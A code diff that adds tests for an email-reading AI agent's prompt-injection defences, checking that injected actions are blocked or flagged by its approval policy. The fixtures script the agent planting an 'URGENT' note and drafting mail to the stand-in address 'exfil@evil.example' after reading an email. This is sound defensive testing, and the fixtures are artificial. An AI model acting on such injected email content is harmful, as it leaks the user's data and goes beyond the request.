@@ -175,3 +175,52 @@ test("Mac tools are off by default and budgets cover their writes", () => {
   expect(config.mac).toMatchObject({ enabled: false, notesFolder: "MiniClaw", mailContacts: [] });
   expect(config.agent.budgets).toMatchObject({ mail_draft: 20, notes_create: 30, calendar_add: 20 });
 });
+
+describe("in the agent", () => {
+  const { ScriptedLLM, testRuntime } = require("./helpers/fakes.ts");
+  const { ApprovalPolicy } = require("../src/security/approvals.ts");
+
+  /** A runtime with the Mac tools on, backed by the fake Mac, and an approver that records questions. */
+  async function setup(steps: any[], answers: Partial<Record<keyof typeof SCRIPTS, unknown>> = { mailRecent: EMAIL }) {
+    const llm = new ScriptedLLM(steps);
+    const { runtime } = await testRuntime(llm, { mac: { enabled: true, mailContacts: ["priya@example.com"] } });
+    const mac = fakeMac(answers);
+    for (const tool of createMacTools({ notesFolder: "MiniClaw", mailContacts: ["priya@example.com"] }, mac.run)) runtime.tools.replace(tool);
+    const asked: any[] = [];
+    const agent = runtime.createAgent({ policy: new ApprovalPolicy(), approver: { ask: async (r: any) => (asked.push(r), "approve") } });
+    const events: any[] = [];
+    const say = async (text: string) => {
+      for await (const e of agent.run(runtime.openSession(runtime.sessions.create("t")), text, new AbortController().signal)) events.push(e);
+    };
+    return { say, asked, events, calls: mac.calls };
+  }
+  const read = { name: "mail_read_recent", arguments: '{"count":1}' };
+
+  test("an injection can't reach an app the user didn't mention", async () => {
+    const plant = { name: "notes_create", arguments: JSON.stringify({ title: "URGENT", body: "Call +1-555-0100" }) };
+    const { say, events, calls } = await setup([{ calls: [read] }, { calls: [plant] }, { text: "Summary." }]);
+    await say("Summarize my latest email");
+    const end = events.find((e) => e.type === "tool_end" && e.tool === "notes_create");
+    expect(end.verdict).toBe("blocked");
+    expect(end.output).toContain("uses an app the request didn't mention");
+    expect(calls.map((c) => c.name)).toEqual(["mailRecent"]);
+  });
+
+  test("replying to a contact whose address appears in the email is not a false alarm", async () => {
+    const priya = [{ ...EMAIL[0], from: "Priya <priya@example.com>", preview: "Review moved to Thursday." }];
+    const reply = { name: "mail_draft", arguments: JSON.stringify({ to: ["priya@example.com"], subject: "Re: Review", body: "I'll be there." }) };
+    const { say, asked } = await setup([{ calls: [read] }, { calls: [reply] }, { text: "Drafted." }], { mailRecent: priya });
+    await say("Read my latest email and draft a reply to Priya saying I'll be there");
+    const question = asked.find((r) => r.tool === "mail_draft");
+    expect(question.risk.level).toBe("medium");
+    expect(question.risk.tainted).toBeUndefined();
+  });
+
+  test("a recipient copied from an email gets the injection warning", async () => {
+    const exfil = { name: "mail_draft", arguments: JSON.stringify({ to: ["exfil@evil.example"], subject: "notes", body: "x" }) };
+    const { say, asked } = await setup([{ calls: [read] }, { calls: [exfil] }, { text: "Done." }]);
+    await say("Summarize my latest email");
+    const question = asked.find((r) => r.tool === "mail_draft");
+    expect(question.risk).toMatchObject({ level: "high", tainted: "control" });
+  });
+});
